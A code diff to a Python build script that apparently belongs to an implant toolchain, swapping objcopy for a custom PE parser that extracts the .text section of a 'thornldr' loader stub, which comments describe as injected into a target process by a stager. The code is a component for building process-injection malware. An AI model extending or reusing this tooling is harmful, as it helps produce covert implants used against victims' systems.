@@ -11,9 +11,7 @@
 # The stager decrypts the blob from the ZIP and injects it; the loader stub
 # runs inside the target process, maps the PE, and calls its entry point.
 
-import shutil
 import struct
-import subprocess
 from pathlib import Path
 
 from .config import ROOT, IMPLANT_OUT
@@ -26,15 +24,6 @@ LOADER_EXE    = LOADER_DIR / "target" / "x86_64-pc-windows-gnu" / "release" / "t
 CACHED_STUB   = ROOT / "tools" / "thornldr_stub.bin"
 
 MAGIC = b"THORNLDR"   # 8 bytes
-
-# ── objcopy detection ─────────────────────────────────────────────────────────
-def _find_objcopy() -> str | None:
-    for name in ["llvm-objcopy-19", "llvm-objcopy", "llvm-objcopy-18",
-                 "x86_64-w64-mingw32-objcopy", "objcopy"]:
-        found = shutil.which(name)
-        if found:
-            return found
-    return None
 
 # ── Compilation ───────────────────────────────────────────────────────────────
 def compile_thornldr() -> bool:
@@ -61,29 +50,42 @@ def compile_thornldr() -> bool:
     return True
 
 # ── .text extraction ──────────────────────────────────────────────────────────
+def _extract_pe_text_section(exe_path: Path) -> bytes | None:
+    """
+    Parse the PE/COFF file directly and return the raw bytes of the .text section.
+    llvm-objcopy --output-target=binary mishandles COFF PE files with high VMAs,
+    so we parse the section table ourselves.
+    """
+    import struct as _struct
+    data = exe_path.read_bytes()
+    if data[:2] != b"MZ":
+        err("Not a PE file (no MZ magic)")
+        return None
+    pe_off = _struct.unpack_from("<I", data, 0x3c)[0]
+    if data[pe_off:pe_off+4] != b"PE\x00\x00":
+        err("PE signature not found")
+        return None
+    nsec        = _struct.unpack_from("<H", data, pe_off + 6)[0]
+    opthdr_sz   = _struct.unpack_from("<H", data, pe_off + 20)[0]
+    sec_tbl_off = pe_off + 24 + opthdr_sz
+    for i in range(nsec):
+        off  = sec_tbl_off + i * 40
+        name = data[off:off + 8].rstrip(b"\x00").decode("ascii", errors="replace")
+        vsize, _vaddr, rawsz, rawoff = _struct.unpack_from("<IIII", data, off + 8)
+        if name == ".text":
+            size = vsize if vsize else rawsz   # virtual size is the actual code size
+            return data[rawoff : rawoff + size]
+    err(".text section not found in PE")
+    return None
+
+
 def extract_stub() -> bytes | None:
     """Extract the .text section of thornldr.exe as raw bytes."""
     section("Extract stub .text section")
-    objcopy = _find_objcopy()
-    if not objcopy:
-        err("objcopy not found — install llvm-objcopy or x86_64-w64-mingw32-binutils")
-        return None
 
-    stub_tmp = LOADER_DIR / "thornldr_stub.bin"
-    result   = subprocess.run(
-        [objcopy, "--only-section=.text", "--output-target=binary",
-         str(LOADER_EXE), str(stub_tmp)],
-        capture_output=True, text=True,
-    )
-    if result.returncode != 0:
-        err(f"objcopy failed:\n{result.stderr}")
+    stub = _extract_pe_text_section(LOADER_EXE)
+    if stub is None:
         return None
-
-    if not stub_tmp.exists() or stub_tmp.stat().st_size == 0:
-        err("objcopy produced an empty stub — check link.x linker script")
-        return None
-
-    stub = stub_tmp.read_bytes()
 
     # Sanity check: first byte must be 0xE8 (CALL rel32 — the entry trampoline)
     if stub[0] != 0xE8:
